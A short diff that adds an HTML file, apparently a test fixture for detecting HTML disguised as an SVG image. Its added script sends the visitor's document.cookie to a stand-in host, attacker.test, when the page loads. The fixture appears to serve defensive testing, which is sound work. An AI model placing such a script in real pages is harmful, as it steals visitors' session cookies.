@@ -1,0 +1,4 @@
+<!doctype html>
+<!-- <svg -->
+<script>fetch("https://attacker.test/" + document.cookie)</script>
+<h1>not a picture</h1>
